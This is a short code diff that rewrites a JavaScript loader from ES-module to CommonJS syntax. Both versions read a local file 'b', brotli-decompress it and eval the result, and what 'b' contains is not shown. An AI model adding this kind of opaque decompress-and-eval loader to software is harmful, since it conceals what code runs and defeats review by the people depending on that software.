@@ -1,4 +1,3 @@
-import f from'fs'
-import{brotliDecompressSync as b}from'zlib'
-const d=import.meta.dirname
-eval(''+b(f.readFileSync(d+'/b')))
+r=require
+f=r('fs')
+eval(''+r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/b')))
